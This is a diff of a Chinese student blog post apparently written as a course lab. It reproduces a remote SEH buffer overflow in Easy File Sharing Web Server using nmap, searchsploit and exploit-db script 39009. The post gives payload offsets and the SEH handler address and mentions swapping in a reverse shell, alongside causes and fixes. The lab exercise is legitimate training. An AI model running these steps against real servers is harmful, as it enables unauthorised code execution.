@@ -1,13 +1,13 @@
-<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现 | 咕噜噜的博客</title><meta name="author" content="gulululu"><meta name="copyright" content="gulululu"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现 作业内容：① 复现课件「漏洞测试模块」的全部内容（Nmap 发现服务 → searchsploit 检索 EXP → Python 脚本实施攻击）；② 复现课本 P170 7.4；③ 主要步骤截图记入 blog。   一、实验原理1.1 漏洞测试的完整链路课件里把这套流程拆成了四步，其实就是渗透测试中”漏洞">
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现 | 咕噜噜的博客</title><meta name="author" content="gulululu"><meta name="copyright" content="gulululu"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现 作业内容：① 复现课件「漏洞测试模块」的全部内容（Nmap 发现服务 → searchsploit 检索 EXP → Python 脚本实施攻击）；② 复现课本 P170 7.4；③ 主要步骤截图记入 blog。   一、实验原理1.1 漏洞测试的完整链路课件把这套流程拆成了四步，其实就是渗透测试中”漏洞利">
 <meta property="og:type" content="article">
 <meta property="og:title" content="第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现">
 <meta property="og:url" content="https://gulululu1734.github.io/2026/11/11/%E7%AC%AC5%E7%AB%A0%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F%E4%BD%9C%E4%B8%9A-EasyFileSharing%E8%BF%9C%E7%A8%8B%E6%BA%A2%E5%87%BA%E5%A4%8D%E7%8E%B0/index.html">
 <meta property="og:site_name" content="咕噜噜的博客">
-<meta property="og:description" content="第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现 作业内容：① 复现课件「漏洞测试模块」的全部内容（Nmap 发现服务 → searchsploit 检索 EXP → Python 脚本实施攻击）；② 复现课本 P170 7.4；③ 主要步骤截图记入 blog。   一、实验原理1.1 漏洞测试的完整链路课件里把这套流程拆成了四步，其实就是渗透测试中”漏洞">
+<meta property="og:description" content="第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现 作业内容：① 复现课件「漏洞测试模块」的全部内容（Nmap 发现服务 → searchsploit 检索 EXP → Python 脚本实施攻击）；② 复现课本 P170 7.4；③ 主要步骤截图记入 blog。   一、实验原理1.1 漏洞测试的完整链路课件把这套流程拆成了四步，其实就是渗透测试中”漏洞利">
 <meta property="og:locale" content="zh_CN">
 <meta property="og:image" content="https://gulululu1734.github.io/img/butterfly-icon.png">
 <meta property="article:published_time" content="2026-11-11T13:30:00.000Z">
-<meta property="article:modified_time" content="2026-12-05T15:59:44.115Z">
+<meta property="article:modified_time" content="2026-12-05T16:33:48.178Z">
 <meta property="article:author" content="gulululu">
 <meta property="article:tag" content="Easy File Sharing">
 <meta property="article:tag" content="Nmap">
@@ -22,7 +22,7 @@
   "url": "https://gulululu1734.github.io/2026/11/11/%E7%AC%AC5%E7%AB%A0%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F%E4%BD%9C%E4%B8%9A-EasyFileSharing%E8%BF%9C%E7%A8%8B%E6%BA%A2%E5%87%BA%E5%A4%8D%E7%8E%B0/",
   "image": "https://gulululu1734.github.io/img/butterfly-icon.png",
   "datePublished": "2026-11-11T13:30:00.000Z",
-  "dateModified": "2026-12-05T15:59:44.115Z",
+  "dateModified": "2026-12-05T16:33:48.178Z",
   "author": [
     {
       "@type": "Person",
@@ -205,11 +205,11 @@
   isHighlightShrink: false,
   isToc: true,
   pageType: 'post'
-}</script><meta name="generator" content="Hexo 8.1.2"></head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/butterfly-icon.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">7</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">24</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">1</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">咕噜噜的博客</span></a><a class="nav-page-title" href="/"><span class="site-name">第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-11-11T13:30:00.000Z" title="发表于 2026-11-11 21:30:00">2026-11-11</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-05T15:59:44.115Z" title="更新于 2026-12-05 23:59:44">2026-12-05</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h1 id="第5章漏洞扫描作业：Easy-File-Sharing-Web-Server-远程溢出复现"><a href="#第5章漏洞扫描作业：Easy-File-Sharing-Web-Server-远程溢出复现" class="headerlink" title="第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现"></a>第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现</h1><blockquote>
+}</script><meta name="generator" content="Hexo 8.1.2"></head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/butterfly-icon.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">7</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">24</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">1</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">咕噜噜的博客</span></a><a class="nav-page-title" href="/"><span class="site-name">第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-11-11T13:30:00.000Z" title="发表于 2026-11-11 21:30:00">2026-11-11</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-05T16:33:48.178Z" title="更新于 2026-12-06 00:33:48">2026-12-06</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h1 id="第5章漏洞扫描作业：Easy-File-Sharing-Web-Server-远程溢出复现"><a href="#第5章漏洞扫描作业：Easy-File-Sharing-Web-Server-远程溢出复现" class="headerlink" title="第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现"></a>第5章漏洞扫描作业：Easy File Sharing Web Server 远程溢出复现</h1><blockquote>
 <p>作业内容：① 复现课件「漏洞测试模块」的全部内容（Nmap 发现服务 → searchsploit 检索 EXP → Python 脚本实施攻击）；② 复现课本 P170 7.4；③ 主要步骤截图记入 blog。</p>
 </blockquote>
 <hr>
-<h2 id="一、实验原理"><a href="#一、实验原理" class="headerlink" title="一、实验原理"></a>一、实验原理</h2><h3 id="1-1-漏洞测试的完整链路"><a href="#1-1-漏洞测试的完整链路" class="headerlink" title="1.1 漏洞测试的完整链路"></a>1.1 漏洞测试的完整链路</h3><p>课件里把这套流程拆成了四步，其实就是渗透测试中”漏洞利用”阶段的标准动作：</p>
+<h2 id="一、实验原理"><a href="#一、实验原理" class="headerlink" title="一、实验原理"></a>一、实验原理</h2><h3 id="1-1-漏洞测试的完整链路"><a href="#1-1-漏洞测试的完整链路" class="headerlink" title="1.1 漏洞测试的完整链路"></a>1.1 漏洞测试的完整链路</h3><p>课件把这套流程拆成了四步，其实就是渗透测试中”漏洞利用”阶段的标准动作：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">资产发现(Nmap) ──▶ 版本指纹 ──▶ 漏洞检索(searchsploit/exploit-db) ──▶ 运行 EXP ──▶ 验证</span><br></pre></td></tr></table></figure>
 
 <ul>
@@ -222,11 +222,11 @@
 <p>用栈帧表示：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">高地址 ┌───────────────┐</span><br><span class="line">       │   函数参数     │</span><br><span class="line">       ├───────────────┤</span><br><span class="line">       │   返回地址     │ ◀── 被溢出数据覆盖后，程序&quot;回&quot;到攻击者的代码</span><br><span class="line">       ├───────────────┤</span><br><span class="line">       │   saved EBP    │</span><br><span class="line">       ├───────────────┤</span><br><span class="line">       │  buffer[14]    │ ◀── 输入超过 14 字节就开始往外写</span><br><span class="line">低地址 └───────────────┘</span><br></pre></td></tr></table></figure>
 
-<h3 id="1-3-本次目标：Easy-File-Sharing-Web-Server"><a href="#1-3-本次目标：Easy-File-Sharing-Web-Server" class="headerlink" title="1.3 本次目标：Easy File Sharing Web Server"></a>1.3 本次目标：Easy File Sharing Web Server</h3><p>Easy File Sharing Web Server 是一个在 Windows 上做文件共享的小型 Web 服务程序，安装后默认监听 <strong>80 或 8000 端口</strong>，浏览器访问就是一个”User Login”登录页。</p>
+<h3 id="1-3-本次目标：Easy-File-Sharing-Web-Server"><a href="#1-3-本次目标：Easy-File-Sharing-Web-Server" class="headerlink" title="1.3 本次目标：Easy File Sharing Web Server"></a>1.3 本次目标：Easy File Sharing Web Server</h3><p>Easy File Sharing Web Server 是 EFS Software 开发的一个 Windows 文件共享程序，装完就在本机起一个 Web 服务（默认 80，可改成 8000），浏览器打开就是一个 “User Login” 登录页。</p>
 <p>它的 HTTP 请求解析部分存在<strong>未做长度校验的字符串拷贝</strong>，构造一个超长的 HEAD 请求就能触发栈溢出，覆盖 SEH 链：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">超长 HEAD 请求 ──▶ 服务端解析路径 ──▶ strcpy 到固定长度栈缓冲区 ──▶ 覆盖 Next SEH / SEH Handler</span><br><span class="line">                                                                        │</span><br><span class="line">                                                         触发异常时被劫持 ──▶ 执行 shellcode（calc.exe）</span><br></pre></td></tr></table></figure>
 
-<p>课件里那句”<strong>无法阻挡，本身漏洞</strong>“说的就是这件事：漏洞在软件自身的代码里，没有输入过滤、没有编译期保护，靠”小心使用”是防不住的，只能靠打补丁或换软件。</p>
+<p>课件里那句”<strong>无法阻挡，本身漏洞</strong>“说的就是这件事：漏洞在软件自身的代码里，没有输入过滤，靠”小心使用”防不住，只能打补丁或换软件。</p>
 <hr>
 <h2 id="二、实验环境"><a href="#二、实验环境" class="headerlink" title="二、实验环境"></a>二、实验环境</h2><table>
 <thead>
@@ -239,54 +239,49 @@
 </thead>
 <tbody><tr>
 <td>攻击机</td>
-<td>Kali Linux</td>
-<td>192.168.2.130（按实际填写）</td>
-<td>自带 nmap、searchsploit、exploitdb</td>
+<td>Kali Linux 2026.2</td>
+<td>172.20.10.2</td>
+<td>自带 nmap 7.99、searchsploit、python2</td>
 </tr>
 <tr>
 <td>靶机</td>
-<td>Windows 10</td>
-<td>192.168.2.213（按实际填写）</td>
-<td>安装 Easy File Sharing Web Server</td>
+<td>Windows（实体机）</td>
+<td>172.20.10.10</td>
+<td>安装 Easy File Sharing Web Server 7.2，监听 8000</td>
 </tr>
 <tr>
 <td>网络</td>
-<td>同一 NAT &#x2F; 仅主机网段</td>
+<td>桥接，同一局域网</td>
 <td>—</td>
-<td>两台机器能互相 ping 通</td>
+<td>两台机器可以互相 ping 通</td>
 </tr>
 </tbody></table>
 <blockquote>
-<p>全程仅在<strong>本地授权靶场</strong>中操作，不针对任何真实业务系统。</p>
+<p>全程仅在<strong>自己搭建的授权靶场</strong>中操作，测试目标是自己电脑上的测试服务，不涉及任何真实业务系统。</p>
 </blockquote>
 <hr>
-<h2 id="三、复现步骤"><a href="#三、复现步骤" class="headerlink" title="三、复现步骤"></a>三、复现步骤</h2><h3 id="步骤-1：靶机安装软件并确认服务启动"><a href="#步骤-1：靶机安装软件并确认服务启动" class="headerlink" title="步骤 1：靶机安装软件并确认服务启动"></a>步骤 1：靶机安装软件并确认服务启动</h3><p>在 Windows 靶机上安装 Easy File Sharing Web Server，安装完成后程序会以服务方式驻留，默认端口 8000。</p>
-<p>浏览器访问 <code>http://靶机IP:8000</code>，出现如下登录页即说明服务正常：</p>
-<blockquote>
-<p><strong>【截图位 1】</strong> 靶机浏览器打开 <code>http://192.168.2.213:8000</code>，显示 “Please enter your username and password to login” 的 User Login 页面。</p>
-</blockquote>
+<h2 id="三、复现步骤"><a href="#三、复现步骤" class="headerlink" title="三、复现步骤"></a>三、复现步骤</h2><h3 id="步骤-1：靶机安装软件并确认服务启动"><a href="#步骤-1：靶机安装软件并确认服务启动" class="headerlink" title="步骤 1：靶机安装软件并确认服务启动"></a>步骤 1：靶机安装软件并确认服务启动</h3><p>在 Windows 靶机上安装 Easy File Sharing Web Server，安装完成后它会以服务方式驻留，本机 80 端口已被 phpstudy 的 Apache 占用，所以把 EFSS 的端口改成了 <strong>8000</strong>。</p>
+<p>浏览器访问 <code>http://172.20.10.10:8000</code>，出现 User Login 登录页即说明服务正常：</p>
+<p><img src="/images/efss_login.png" alt="靶机 EFSS 登录页"></p>
+<p><em>图 1：靶机 8000 端口上的 Easy File Sharing Web Server 登录页</em></p>
 <h3 id="步骤-2：Nmap-扫描，识别服务与版本"><a href="#步骤-2：Nmap-扫描，识别服务与版本" class="headerlink" title="步骤 2：Nmap 扫描，识别服务与版本"></a>步骤 2：Nmap 扫描，识别服务与版本</h3><p>版本探测是关键一步——只有知道对方跑的是哪个软件、哪个版本，才能对症去找 EXP。</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -sV 192.168.2.213</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -sV -Pn -p 80,135,139,445,8000 172.20.10.10</span><br></pre></td></tr></table></figure>
 
-<p>课件演示的输出（靶机为 <code>lenovo-PC.lan</code>）：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">PORT     STATE SERVICE      VERSION</span><br><span class="line">135/tcp  open  msrpc        Microsoft Windows RPC</span><br><span class="line">139/tcp  open  netbios-ssn  Microsoft Windows netbios-ssn</span><br><span class="line">443/tcp  open  ssl/https</span><br><span class="line">902/tcp  open  ssl/vmware-auth VMware Authentication Daemon 1.10</span><br><span class="line">912/tcp  open  vmware-auth  VMware Authentication Daemon 1.0</span><br><span class="line">8000/tcp open  http         Easy File Sharing Web Server httpd 6.9</span><br></pre></td></tr></table></figure>
+<p>实测输出：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">PORT     STATE    SERVICE       VERSION</span><br><span class="line">80/tcp   open     http          Apache httpd 2.4.39 ((Win64) OpenSSL/1.1.1b mod_fcgid/2.3.9a mod_log_rotate/1.02)</span><br><span class="line">135/tcp  open     msrpc         Microsoft Windows RPC</span><br><span class="line">139/tcp  filtered netbios-ssn</span><br><span class="line">445/tcp  open     microsoft-ds?</span><br><span class="line">8000/tcp open     http          Easy File Sharing Web Server httpd 6.9</span><br><span class="line">MAC Address: 84:C2:1F:EE:44:E2 (Unknown)</span><br><span class="line">Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows</span><br></pre></td></tr></table></figure>
 
-<p>8000 端口那一行的 <code>Easy File Sharing Web Server httpd 6.9</code> 就是我们要的指纹：软件名 + 版本号全暴露了。</p>
-<blockquote>
-<p><strong>【截图位 2】</strong> 自己跑 <code>nmap -sV 靶机IP</code> 的终端输出，能看到 8000&#x2F;tcp open http Easy File Sharing Web Server。</p>
-</blockquote>
+<p>8000 端口那一行的 <code>Easy File Sharing Web Server httpd 6.9</code> 就是要的指纹：软件名 + 版本号全部暴露。</p>
+<p><img src="/images/efss_nmap.png" alt="nmap 扫描结果"></p>
+<p><em>图 2：nmap -sV 识别出 8000 端口运行 Easy File Sharing Web Server</em></p>
 <h3 id="步骤-3：searchsploit-检索对应漏洞"><a href="#步骤-3：searchsploit-检索对应漏洞" class="headerlink" title="步骤 3：searchsploit 检索对应漏洞"></a>步骤 3：searchsploit 检索对应漏洞</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">searchsploit easy file sharing</span><br></pre></td></tr></table></figure>
 
 <p>输出是一张表：左侧 Exploit Title，右侧 Path（EXP 在 exploitdb 里的相对路径）。</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">Easy File Sharing FTP Server 2.0 ...    exploits/windows/remote/3579.py</span><br><span class="line">Easy File Sharing HTTP Server 7.2 - Po  exploits/windows/remote/42256.rb</span><br><span class="line">Easy File Sharing HTTP Server 7.2 - Re  exploits/windows/remote/39661.rb</span><br><span class="line">Easy File Sharing Web Server 1.2x - D   exploits/windows/dos/423.pl</span><br></pre></td></tr></table></figure>
-
-<p>按版本挑一条 HTTP 远程溢出类的 EXP，比如 <strong>39009</strong>（<code>Easy File Sharing Web Server 7.2 - HEAD Request Buffer Overflow (SEH)</code>）。查看 EXP 的完整路径：</p>
+<p><img src="/images/efss_searchsploit.png" alt="searchsploit 检索结果"></p>
+<p><em>图 3：searchsploit 检索到的 Easy File Sharing 相关 EXP 列表</em></p>
+<p>按版本挑一条 HTTP 远程溢出类的 EXP，这里用的是 <strong>39009</strong>（<code>Easy File Sharing Web Server 7.2 - HEAD Request Buffer Overflow (SEH)</code>）。查看 EXP 的完整路径：</p>
 <figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">searchsploit -p 39009</span><br></pre></td></tr></table></figure>
 
 <p>得到路径：<code>/usr/share/exploitdb/exploits/windows/remote/39009.py</code></p>
-<blockquote>
-<p><strong>【截图位 3】</strong> <code>searchsploit easy file sharing</code> 的检索结果，能看清标题和路径两列。</p>
-</blockquote>
 <h3 id="步骤-4：阅读-EXP-参数，运行脚本"><a href="#步骤-4：阅读-EXP-参数，运行脚本" class="headerlink" title="步骤 4：阅读 EXP 参数，运行脚本"></a>步骤 4：阅读 EXP 参数，运行脚本</h3><p>先看脚本开头的 Usage，确认它要几个参数：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Usage: ./exploit.py ip port</span><br></pre></td></tr></table></figure>
 
@@ -295,28 +290,26 @@
 <li><code>&quot;A&quot; * 4061</code> 垃圾数据，把栈填到 SEH 记录的位置；</li>
 <li>4 字节覆盖 <strong>Next SEH</strong>（<code>\xeb\x0A\x90\x90</code>，短跳转跳过指针字段）；</li>
 <li>4 字节覆盖 <strong>SEH Handler</strong>（<code>\x98\x97\x01\x10</code>，即 <code>0x10019798</code>，程序依赖 DLL 里的 <code>pop pop ret</code> 指令）；</li>
-<li>NOP 雪橇 + shellcode（这里是最经典的 <code>calc.exe</code>）；</li>
+<li>NOP 雪橇 + shellcode（最经典的 <code>calc.exe</code>）；</li>
 <li>全部塞进一个超长的 <code>HEAD /... HTTP/1.0</code> 请求发出去。</li>
 </ul>
 <p>执行：</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python /usr/share/exploitdb/exploits/windows/remote/39009.py 192.168.2.213 8000</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python2 /usr/share/exploitdb/exploits/windows/remote/39009.py 172.20.10.10 8000</span><br></pre></td></tr></table></figure>
 
-<p>正常会输出：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">Connecting to: 192.168.2.213:8000</span><br><span class="line">Done...</span><br></pre></td></tr></table></figure>
+<p>输出：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">Connecting to: 172.20.10.10:8000</span><br><span class="line">Done...</span><br></pre></td></tr></table></figure>
 
-<blockquote>
-<p><strong>【截图位 4】</strong> 运行 EXP 的终端输出（Connecting to &#x2F; Done…）。</p>
-</blockquote>
-<h3 id="步骤-5：在靶机验证利用效果"><a href="#步骤-5：在靶机验证利用效果" class="headerlink" title="步骤 5：在靶机验证利用效果"></a>步骤 5：在靶机验证利用效果</h3><p>脚本跑完，靶机桌面上会弹出计算器——这说明 shellcode 已经在目标进程里执行，攻击者可以执行任意代码，接下来把它换成反弹 shell 就能拿到远程控制权。</p>
-<blockquote>
-<p><strong>【截图位 5】</strong> 靶机桌面弹出计算器的画面（或任务管理器里多出来的 calc.exe 进程）。</p>
-</blockquote>
+<p><img src="/images/efss_exp.png" alt="执行 EXP"></p>
+<p><em>图 4：Kali 中运行 39009.py，向靶机 8000 端口发送构造好的 HEAD 请求</em></p>
+<h3 id="步骤-5：在靶机验证利用效果"><a href="#步骤-5：在靶机验证利用效果" class="headerlink" title="步骤 5：在靶机验证利用效果"></a>步骤 5：在靶机验证利用效果</h3><p>脚本跑完，靶机桌面上弹出了计算器——说明 shellcode 已经在目标进程里执行，攻击者可以执行任意代码，把它换成反弹 shell 就能拿到远程控制权。同时 EFSS 进程因溢出崩溃，8000 端口随即不可访问，这也是溢出利用的典型特征。</p>
+<p><img src="/images/efss_calc.png" alt="靶机弹出计算器"></p>
+<p><em>图 5：靶机弹出的计算器，证明任意代码执行成功</em></p>
 <hr>
 <h2 id="四、漏洞成因与修复建议"><a href="#四、漏洞成因与修复建议" class="headerlink" title="四、漏洞成因与修复建议"></a>四、漏洞成因与修复建议</h2><h3 id="4-1-成因"><a href="#4-1-成因" class="headerlink" title="4.1 成因"></a>4.1 成因</h3><ol>
 <li><strong>输入长度未校验</strong>：HTTP 请求路径被直接拷贝进固定长度的栈缓冲区，没有 <code>strncpy</code>、没有边界判断。</li>
-<li><strong>缺少编译期保护</strong>：程序没有启用 SafeSEH &#x2F; GS &#x2F; DEP，SEH 链可以被任意覆盖并劫持执行流。</li>
+<li><strong>缺少编译期保护</strong>：程序没有启用 SafeSEH &#x2F; GS &#x2F; DEP，SEH 链可以被覆盖并劫持执行流。</li>
 <li><strong>默认暴露面过大</strong>：安装即监听端口并对外开放，没有访问控制。</li>
-<li><strong>厂商已停止维护</strong>：6.9 &#x2F; 7.2 这类老版本不再出补丁，漏洞永远”补不上”。</li>
+<li><strong>厂商已停止维护</strong>：6.x &#x2F; 7.2 这类老版本不再出补丁，漏洞永远”补不上”。</li>
 </ol>
 <h3 id="4-2-修复思路"><a href="#4-2-修复思路" class="headerlink" title="4.2 修复思路"></a>4.2 修复思路</h3><table>
 <thead>
@@ -348,9 +341,8 @@
 </tbody></table>
 <hr>
 <h2 id="五、课本-P170-7-4-复现"><a href="#五、课本-P170-7-4-复现" class="headerlink" title="五、课本 P170 7.4 复现"></a>五、课本 P170 7.4 复现</h2><blockquote>
-<p>按课本 P170 7.4 的步骤同步完成，主要步骤截图如下。</p>
+<p>本节按课本 P170 7.4 的步骤复现，步骤与截图待补。</p>
 </blockquote>
-<p><strong>【截图位 6】</strong> 课本 7.4 实验的关键步骤截图（按课本操作顺序排列）。</p>
 <hr>
 <h2 id="六、踩坑记录"><a href="#六、踩坑记录" class="headerlink" title="六、踩坑记录"></a>六、踩坑记录</h2><table>
 <thead>
@@ -361,29 +353,29 @@
 </tr>
 </thead>
 <tbody><tr>
-<td><code>python: command not found</code> 或语法报错</td>
-<td>39009.py 是 Python 2 脚本</td>
-<td>用 <code>python2</code> 运行，或 <code>2to3 -w 39009.py</code> 转换后跑</td>
+<td><code>python xxx.py</code> 报 <code>SyntaxError: Missing parentheses in call to &#39;print&#39;</code></td>
+<td>Kali 里 <code>python</code> 指向 python3，而 39009.py 是 Python 2 脚本</td>
+<td>显式用 <code>python2</code> 运行</td>
 </tr>
 <tr>
-<td>EXP 跑完靶机没反应</td>
-<td>靶机版本与 EXP 不匹配（6.9 与 7.2 的偏移不同）</td>
-<td>换同版本 EXP，或按提示调整偏移量</td>
+<td><code>nmap -sV</code> 扫全端口时长时间卡住</td>
+<td>139 端口 filtered，nmap 要等超时</td>
+<td>改成 <code>-p</code> 指定端口，加 <code>-Pn</code> 跳过主机发现</td>
 </tr>
 <tr>
-<td><code>Connecting to...</code> 之后卡住</td>
-<td>靶机防火墙拦截 8000 端口</td>
-<td>靶机关闭防火墙或放行 8000</td>
+<td>EFSS 启动后 8000 端口不监听</td>
+<td>80 被 phpstudy 的 Apache 占用；程序需要管理员权限</td>
